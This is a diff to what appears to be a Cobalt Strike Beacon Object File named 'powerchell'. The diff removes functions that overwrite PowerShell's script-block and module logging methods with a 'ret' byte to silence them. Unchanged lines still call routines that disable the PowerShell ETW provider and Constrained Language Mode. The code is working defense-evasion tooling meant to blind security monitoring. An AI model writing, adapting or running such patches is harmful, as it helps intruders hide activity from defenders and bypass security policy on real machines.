@@ -532,31 +532,6 @@ static BOOL PatchSystemPolicyGetSystemLockdownPolicy(AppDomain* pAppDomain)
         ARRAYSIZE(p));
 }
 
-static BOOL PatchScriptBlockLogging(AppDomain* pAppDomain)
-{
-    const unsigned char p[] = { 0xC3 }; // ret
-    BOOL okAny = FALSE;
-
-    // Best-effort across PS versions
-    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ScriptBlock", L"LogScriptBlock", 2, p, ARRAYSIZE(p));
-    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ScriptBlock", L"LogScriptBlock", 3, p, ARRAYSIZE(p));
-    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ScriptBlock", L"LogScriptBlockCreation", 2, p, ARRAYSIZE(p));
-    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ScriptBlock", L"LogScriptBlockInvocation", 1, p, ARRAYSIZE(p));
-
-    return okAny;
-}
-
-static BOOL PatchModuleLogging(AppDomain* pAppDomain)
-{
-    const unsigned char p[] = { 0xC3 }; // ret
-    BOOL okAny = FALSE;
-
-    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ModuleIntrinsics", L"LogModule", 1, p, ARRAYSIZE(p));
-    okAny |= PatchManagedMethodByName(pAppDomain, L"System.Management.Automation", L"System.Management.Automation.ModuleIntrinsics", L"LogModule", 2, p, ARRAYSIZE(p));
-
-    return okAny;
-}
-
 static void PatchAllTheThings(AppDomain* pAppDomain)
 {
     if (!DisablePowerShellEtwProvider(pAppDomain))
@@ -570,12 +545,6 @@ static void PatchAllTheThings(AppDomain* pAppDomain)
 
     if (!PatchSystemPolicyGetSystemLockdownPolicy(pAppDomain))
         BeaconPrintf(CALLBACK_ERROR, "[powerchell] Failed to disable CLM");
-
-    if (!PatchScriptBlockLogging(pAppDomain))
-        BeaconPrintf(CALLBACK_ERROR, "[powerchell] Failed to disable Script Block Logging (best-effort)");
-
-    if (!PatchModuleLogging(pAppDomain))
-        BeaconPrintf(CALLBACK_ERROR, "[powerchell] Failed to disable Module Logging (best-effort)");
 }
 
 // ---------------------------
